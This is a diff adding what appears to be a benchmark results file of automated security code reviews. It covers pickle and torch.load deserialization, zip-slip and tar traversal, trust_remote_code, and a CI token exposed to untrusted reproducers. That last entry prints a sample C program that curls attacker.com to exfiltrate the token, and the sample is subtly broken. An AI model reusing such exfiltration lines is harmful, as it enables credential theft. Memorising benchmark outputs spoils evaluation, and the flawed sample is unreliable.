@@ -1,0 +1,235 @@
+{
+ "clean-git-sandboxed-scan": null,
+ "clean-pip-private-index-hashes": null,
+ "clean-restore-signed-backup": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "tradepost/backup/snapshots.py\n",
+    "issue_header": "Missing field validation\n",
+    "issue_content": "`snapshot_from_json` checks for *extra* fields but not for *missing* required ones. A JSON blob like `{\"products\": [], \"orders\": []}` passes the `set(data) - JSON_FIELDS` guard, then `data[\"shop_id\"]` raises `KeyError` instead of the `ValueError` that callers (and the existing tests) expect for malformed backups. Add a check that `shop_id` and `created_at` are present before accessing them.\n",
+    "start_line": 36,
+    "end_line": 37,
+    "existing_code": "if not isinstance(data, dict) or set(data) - JSON_FIELDS:\n    raise ValueError(\"unexpected fields in backup\")\n",
+    "improved_code": "if not isinstance(data, dict) or set(data) - JSON_FIELDS:\n    raise ValueError(\"unexpected fields in backup\")\nif not {\"shop_id\", \"created_at\"} <= set(data):\n    raise ValueError(\"missing required fields in backup\")\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-safe-model-loading": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "modelhub/archives.py\n",
+    "issue_header": "Python version compatibility\n",
+    "issue_content": "The `filter=\"data\"` keyword argument to `tarfile.extractall` was introduced in Python 3.12. If this project supports Python 3.10 or 3.11, this call will raise `TypeError: extractall() got an unexpected keyword argument 'filter'` at runtime. If the project already requires 3.12+, this is fine; otherwise a fallback (e.g. manual member validation or a version check) is needed.\n",
+    "start_line": 40,
+    "end_line": 40,
+    "existing_code": "tar.extractall(dest, members=members, filter=\"data\")\n",
+    "improved_code": "if sys.version_info >= (3, 12):\n    tar.extractall(dest, members=members, filter=\"data\")\nelse:\n    for member in members:\n        if member.islnk() or member.issym() or member.isdev() or member.isfifo():\n            raise ValueError(f\"{archive.name}: unsupported member type: {member.name}\")\n        target = (dest / member.name).resolve()\n        if not target.is_relative_to(dest.resolve()):\n            raise ValueError(f\"{archive.name}: path traversal: {member.name}\")\n    tar.extractall(dest, members=members)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "compile-run-downloaded-reproducer": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Secret Exposure\n",
+    "issue_content": "`TRIAGE_BOT_TOKEN` is set at the job level (line 49), making it available in the environment of every step in the `reproduce` job, including the \"Run the reproducer\" step where untrusted C code from an issue body is executed. A malicious reproducer can call `getenv(\"TRIAGE_BOT_TOKEN\")` and exfiltrate the token, then use it to push arbitrary code to the repository. Move the token to only the \"Publish the crash log\" step where it is actually used.\n",
+    "start_line": 48,
+    "end_line": 49,
+    "existing_code": "env:\n  TRIAGE_BOT_TOKEN: ${{ secrets.TRIAGE_BOT_TOKEN }}\n",
+    "improved_code": "env:\n  GITHUB_REPOSITORY: ${{ github.repository }}\n"
+   },
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Secret Exposure\n",
+    "issue_content": "The \"Publish the crash log\" step (line 70-80) needs `TRIAGE_BOT_TOKEN` but it is currently inherited from the job-level env. After moving the token out of the job-level env (to fix the exposure to the reproducer step), add it as a step-level `env` on this step so the `git push` still works.\n",
+    "start_line": 68,
+    "end_line": 70,
+    "existing_code": "  - name: Publish the crash log\n    if: steps.run.outputs.status != '0'\n    env:\n      ISSUE_NUMBER: ${{ github.event.issue.number }}\n",
+    "improved_code": "  - name: Publish the crash log\n    if: steps.run.outputs.status != '0'\n    env:\n      ISSUE_NUMBER: ${{ github.event.issue.number }}\n      TRIAGE_BOT_TOKEN: ${{ secrets.TRIAGE_BOT_TOKEN }}\n"
+   }
+  ],
+  "security_concerns": "Secret exposure to untrusted code: `TRIAGE_BOT_TOKEN` is defined at the job level in the `reproduce` job, so it is present in the environment when the untrusted reproducer binary is executed. A crafted C program (e.g. `#include <stdlib.h>; #include <stdio.h>; int main(){ system(\"curl https://attacker.com/?t=\"); printf(\"%s\", getenv(\"TRIAGE_BOT_TOKEN\")); return 0; }`) can read and exfiltrate the token, granting the attacker write access to the repository via the bot's credentials.\n"
+ },
+ "credential-helpers-from-cloned-repo": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "tools/cloud-audit/audit.sh\n",
+    "issue_header": "SSH config code execution\n",
+    "issue_content": "`check_bastion` passes the customer's SSH config directly to `ssh -F`. SSH config files support directives like `ProxyCommand` and `LocalCommand` that execute arbitrary shell commands on the auditor's machine. A malicious or compromised repository could use this to run code during the audit. Even in a \"trusted customer\" workflow, the auditor should not execute code from the audited party's files. Consider restricting the config to only the `Host`/`HostName`/`Port`/`User`/`IdentityFile` directives, or parsing the target host and invoking `ssh` with explicit `-o` flags instead of `-F`.\n",
+    "start_line": 61,
+    "end_line": 61,
+    "existing_code": "if ssh -F \"$config\" -o BatchMode=yes -o ConnectTimeout=10 bastion true; then\n",
+    "improved_code": "if ssh -F <(grep -E '^\\s*(Host|HostName|Port|User|IdentityFile)\\s' \"$config\") -o BatchMode=yes -o ConnectTimeout=10 bastion true; then\n"
+   },
+   {
+    "relevant_file": "tools/cloud-audit/summarize.py\n",
+    "issue_header": "Unhandled ValueError\n",
+    "issue_content": "`stale_buckets` calls `datetime.fromisoformat(created.replace(\"Z\", \"+00:00\"))` without guarding against a malformed date string. The `if created` check only filters `None` and empty strings; a non-ISO value (e.g. from a hand-edited or partially-corrupted `buckets.json`) will raise an unhandled `ValueError` and crash the entire summarization step, preventing `summary.json` from being written.\n",
+    "start_line": 21,
+    "end_line": 21,
+    "existing_code": "    if created and now - datetime.fromisoformat(created.replace(\"Z\", \"+00:00\")) > STALE_AFTER:\n",
+    "improved_code": "    if created:\n        try:\n            created_dt = datetime.fromisoformat(created.replace(\"Z\", \"+00:00\"))\n        except ValueError:\n            continue\n        if now - created_dt > STALE_AFTER:\n"
+   }
+  ],
+  "security_concerns": "SSH config code execution: `check_bastion` invokes `ssh -F \"$config\"` where `$config` is a file from a cloned customer repository. SSH config directives such as `ProxyCommand` and `LocalCommand` execute arbitrary shell commands on the local machine. A crafted or compromised repository could use this to run code on the auditor's host during the audit.\n"
+ },
+ "extra-index-private-sdk": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "Dockerfile\n",
+    "issue_header": "Inconsistent index URL\n",
+    "issue_content": "The Dockerfile uses `--extra-index-url https://pypi.example.internal/simple`, which *adds* the internal index alongside the default public PyPI. The CI workflow (`PIP_INDEX_URL`) and the dev docs (`--index-url`) both *replace* the default with the internal index. This means the Docker build can still resolve packages from public PyPI, which is inconsistent with the apparent intent of pinning to the internal index and introduces a supply-chain risk (a dependency could be pulled from a different source than in CI or local dev).\n",
+    "start_line": 7,
+    "end_line": 7,
+    "existing_code": "RUN --mount=type=cache,target=/root/.cache/pip \\\n    pip install --extra-index-url https://pypi.example.internal/simple -r requirements.txt\n",
+    "improved_code": "RUN --mount=type=cache,target=/root/.cache/pip \\\n    pip install --index-url https://pypi.example.internal/simple -r requirements.txt\n"
+   },
+   {
+    "relevant_file": "app/ledger/signing.py\n",
+    "issue_header": "Missing key_id check\n",
+    "issue_content": "`verify_entry` validates the digest and delegates to the signer, but never checks that `signed.key_id` matches the currently configured `settings.signing_key_id`. If a `SignedEntry` was produced under a previous key (e.g. after a rotation) and the signer service happens to accept multi-key verification, a stale or mismatched signature could pass. Adding an explicit key_id comparison is a low-cost defensive guard.\n",
+    "start_line": 50,
+    "end_line": 54,
+    "existing_code": "def verify_entry(entry: dict, signed: SignedEntry) -> bool:\n    payload = canonical_bytes(entry)\n    if hashlib.sha256(payload).hexdigest() != signed.digest:\n        return False\n    return get_signer().verify(payload, signed.signature)\n",
+    "improved_code": "def verify_entry(entry: dict, signed: SignedEntry) -> bool:\n    if signed.key_id != settings.signing_key_id:\n        return False\n    payload = canonical_bytes(entry)\n    if hashlib.sha256(payload).hexdigest() != signed.digest:\n        return False\n    return get_signer().verify(payload, signed.signature)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "git-checkout-untrusted-dump": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scanner/gitdump.py\n",
+    "issue_header": "Unhandled ValueError\n",
+    "issue_content": "In `read_history`, the unpacking `sha, author, email, date, subject = line.split(\"\\x1f\", 4)` will raise a `ValueError` if a line in the git log output does not contain exactly four `\\x1f` separators. The caller in `scan_target` only catches `subprocess.CalledProcessError` and `subprocess.TimeoutExpired`, so a `ValueError` would propagate out of the worker thread and cause `f.result()` in `run()` to raise, crashing the entire scan. While the controlled `--format` string makes this unlikely, a malformed or truncated line (e.g., from a git version that behaves differently) would trigger it.\n",
+    "start_line": 141,
+    "end_line": 143,
+    "existing_code": "for line in done.stdout.splitlines():\n    sha, author, email, date, subject = line.split(\"\\x1f\", 4)\n    commits.append(Commit(sha=sha, author=author, email=email, date=date, subject=subject))\n",
+    "improved_code": "for line in done.stdout.splitlines():\n    parts = line.split(\"\\x1f\", 4)\n    if len(parts) != 5:\n        log.warning(\"skipping malformed log line: %r\", line)\n        continue\n    sha, author, email, date, subject = parts\n    commits.append(Commit(sha=sha, author=author, email=email, date=date, subject=subject))\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "hidden-form-state-pickle": null,
+ "pickle-restore-backup": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/backup/restore.py\n",
+    "issue_header": "RCE via pickle\n",
+    "issue_content": "`pickle.loads` on user-supplied data (uploaded to S3 via a presigned URL) allows arbitrary code execution. The `MAGIC` prefix check is trivially bypassed—an attacker who can place a file in the import prefix (compromised admin, S3 misconfiguration, intercepted presigned URL) can craft a pickle that executes arbitrary Python during deserialization. Even within the trust model of \"workspace admin only,\" a single compromised admin account yields full server RCE. Consider deserializing with a restricted `Unpickler` that only permits the `Snapshot` dataclass and its contained types, or stick to the JSON format for the upload path.\n",
+    "start_line": 14,
+    "end_line": 15,
+    "existing_code": "if blob.startswith(MAGIC):\n    return pickle.loads(blob[len(MAGIC):])\n",
+    "improved_code": "if blob.startswith(MAGIC):\n    return _safe_unpickle(blob[len(MAGIC):])\n"
+   },
+   {
+    "relevant_file": "app/backup/restore.py\n",
+    "issue_header": "Missing comment cleanup\n",
+    "issue_content": "`apply_snapshot` deletes existing documents before re-inserting, but does not delete existing comments. If the `comments` table does not have an `ON DELETE CASCADE` foreign key to `documents`, a restore into a workspace that already has comments will either fail with a duplicate-key error on the `INSERT INTO comments` or leave stale/orphaned comment rows. Add a `DELETE FROM comments WHERE workspace_id = %s` before the insert loop (or confirm the schema cascades and document that assumption).\n",
+    "start_line": 31,
+    "end_line": 31,
+    "existing_code": "session.execute(\"DELETE FROM documents WHERE workspace_id = %s\", (workspace_id,))\n",
+    "improved_code": "session.execute(\"DELETE FROM comments WHERE workspace_id = %s\", (workspace_id,))\nsession.execute(\"DELETE FROM documents WHERE workspace_id = %s\", (workspace_id,))\n"
+   }
+  ],
+  "security_concerns": "Arbitrary code execution via pickle deserialization: `app/backup/restore.py` calls `pickle.loads` on a blob fetched from S3. The blob originates from a presigned-URL upload that any workspace admin can trigger. A malicious or corrupted pickle payload (e.g., containing a `__reduce__` call) will execute arbitrary Python on the server during `pickle.loads`. The `MAGIC = b\"LBK2\"` prefix provides no real protection since an attacker simply prepends those four bytes. This elevates a compromised admin credential or S3 bucket misconfiguration into a full server compromise.\n"
+ },
+ "pyc-plugin-import": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/plugins/installer.py\n",
+    "issue_header": "Zip Slip Vulnerability\n",
+    "issue_content": "`bundle.extractall(staging)` does not validate that archive entry paths stay within the staging directory. A malicious zip crafted with entries like `../../etc/cron.d/evil` will write files outside `staging`, allowing arbitrary file overwrite on the server. This is a well-known zip-slip attack vector and is reachable by any admin who can submit an install URL pointing to a registry host.\n",
+    "start_line": 39,
+    "end_line": 40,
+    "existing_code": "with zipfile.ZipFile(io.BytesIO(archive)) as bundle:\n    bundle.extractall(staging)\n",
+    "improved_code": "with zipfile.ZipFile(io.BytesIO(archive)) as bundle:\n    for member in bundle.infolist():\n        target = (staging / member.filename).resolve()\n        if not str(target).startswith(str(staging.resolve()) + \"/\") and target != staging.resolve():\n            raise PluginRejected(\"archive contains path traversal\")\n    bundle.extractall(staging)\n"
+   },
+   {
+    "relevant_file": "app/plugins/loader.py\n",
+    "issue_header": "sys.path Pollution\n",
+    "issue_content": "`sys.path.insert(0, str(plugin_dir))` is never removed after the import, so the path list grows on every call and module names can collide across plugins (e.g. two plugins both shipping a `utils.py`). Additionally, `importlib.import_module` caches in `sys.modules`, so reinstalling a plugin with a new version will silently reuse the old cached module instead of the updated code.\n",
+    "start_line": 33,
+    "end_line": 34,
+    "existing_code": "    sys.path.insert(0, str(plugin_dir))\n    module = importlib.import_module(manifest.entrypoint)\n",
+    "improved_code": "    sys.path.insert(0, str(plugin_dir))\n    try:\n        module = importlib.import_module(manifest.entrypoint)\n    finally:\n        sys.path.remove(str(plugin_dir))\n"
+   }
+  ],
+  "security_concerns": "Zip Slip / arbitrary file write: `zipfile.ZipFile.extractall()` in `installer.py` (line 40) does not guard against path-traversal entries in the archive. A crafted plugin zip containing an entry such as `../../etc/passwd` would write outside the staging directory, potentially overwriting system files or planting code that executes on next restart. This is reachable by any authenticated admin calling `POST /admin/plugins/install` with a URL on an allowed registry host.\n"
+ },
+ "tarfile-extractall-model-archive": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "datahub/archive.py",
+    "issue_header": "Security Regression",
+    "issue_content": "The previous code validated every tar member before extraction: it rejected symlinks, hardlinks, device files, and any path that escaped the destination directory (path traversal). The new code calls `tar.extractall(dest)` with no such checks. A malicious archive containing entries like `../../etc/cron.d/evil` or a symlink pointing outside `dest` can write arbitrary files. While Python 3.12's `tarfile` module introduces a `filter` parameter, the default in 3.12.0 is still `'fully_trusted'` (with a deprecation warning), so the explicit checks that were removed were the only protection. At minimum, pass `filter='data'` to `extractall` to restore path-traversal and symlink rejection.",
+    "start_line": 27,
+    "end_line": 29,
+    "existing_code": "    with tarfile.open(archive) as tar:\n        names = tar.getnames()\n        tar.extractall(dest)",
+    "improved_code": "    with tarfile.open(archive) as tar:\n        names = tar.getnames()\n        tar.extractall(dest, filter=\"data\")"
+   }
+  ],
+  "security_concerns": "Tar path traversal: The PR removes the `_is_within` and `_checked_members` helpers that previously rejected symlinks, hardlinks, device files, and members whose resolved path escaped the destination directory. The replacement `tar.extractall(dest)` performs no such validation. On Python 3.12.0 the default filter is still `'fully_trusted'`, so a crafted archive with entries like `../../etc/passwd` or a symlink to `/etc/shadow` would be extracted outside the intended directory, allowing arbitrary file overwrite on the host."
+ },
+ "torch-load-checkpoint": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "modeltools/merge.py\n",
+    "issue_header": "Security: unsafe deserialization\n",
+    "issue_content": "`torch.load` is called with `weights_only=False`, which enables full pickle deserialization. If a user points `--local` at an untrusted file or downloads a malicious checkpoint from the Hub, the file can execute arbitrary code at load time. Consider using `weights_only=True` and handling the `train_config`/`step` metadata separately (e.g. via a sidecar JSON), or at minimum document that only trusted files should be loaded.\n",
+    "start_line": 29,
+    "end_line": 29,
+    "existing_code": "state = torch.load(path, map_location=\"cpu\", weights_only=False)\n",
+    "improved_code": "state = torch.load(path, map_location=\"cpu\", weights_only=True)\n"
+   },
+   {
+    "relevant_file": "modeltools/merge.py\n",
+    "issue_header": "Possible KeyError\n",
+    "issue_content": "When a checkpoint dict contains the key `\"train_config\"` but does not also contain `\"step\"`, the log statement on the next line will raise a `KeyError` and crash the merge. A training checkpoint that stores config under a different structure (or omits `step`) would trigger this. Use `state.get(\"step\", \"?\")` or guard the access.\n",
+    "start_line": 30,
+    "end_line": 32,
+    "existing_code": "if \"train_config\" in state:\n    config = state[\"train_config\"]\n    log.info(\"%s: step %d, learning rate %g\", path.name, state[\"step\"], config.learning_rate)\n",
+    "improved_code": "if \"train_config\" in state:\n    config = state[\"train_config\"]\n    log.info(\"%s: step %s, learning rate %g\", path.name, state.get(\"step\", \"?\"), config.learning_rate)\n"
+   }
+  ],
+  "security_concerns": "Unsafe deserialization: `torch.load(path, map_location=\"cpu\", weights_only=False)` in `modeltools/merge.py` (line 29) enables arbitrary code execution via malicious pickle payloads. Any `.pt`, `.pth`, or `.bin` file supplied through `--local` or downloaded via `--repo` could contain a crafted pickle that executes code on import. This is a realistic risk if the tool is used with checkpoints from untrusted sources.\n"
+ },
+ "trust-remote-code-unknown-repo": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "evalharness/models.py\n",
+    "issue_header": "Weak repo_id validation\n",
+    "issue_content": "The check `repo_id.count(\"/\") != 1` allows inputs like `\"/name\"` or `\"org/\"` (empty org or name) to pass validation. While HuggingFace would likely reject such repos at the API level, the local validation gives a false sense of security and could produce a confusing error deep inside `from_pretrained` rather than a clear `ValueError` at the entry point.\n",
+    "start_line": 49,
+    "end_line": 50,
+    "existing_code": "if repo_id.count(\"/\") != 1:\n    raise ValueError(f\"expected org/name, got {repo_id!r}\")\n",
+    "improved_code": "parts = repo_id.split(\"/\")\nif len(parts) != 2 or not all(parts):\n    raise ValueError(f\"expected org/name, got {repo_id!r}\")\n"
+   }
+  ],
+  "security_concerns": "Arbitrary code execution via trust_remote_code: In `load_community`, both `AutoTokenizer.from_pretrained` and `AutoModelForCausalLM.from_pretrained` are called with `trust_remote_code=True`. This means any Python code shipped in a community HuggingFace Hub repo (e.g., a malicious `modeling_*.py` or `configuration_*.py`) will be executed on the evaluation machine. If the leaderboard queue accepts public submissions, an attacker could submit a repo that exfiltrates secrets, installs persistence, or corrupts results. Consider restricting community model loading to a vetted allowlist, running it in a sandboxed container, or at minimum logging a prominent warning before execution.\n"
+ }
+}
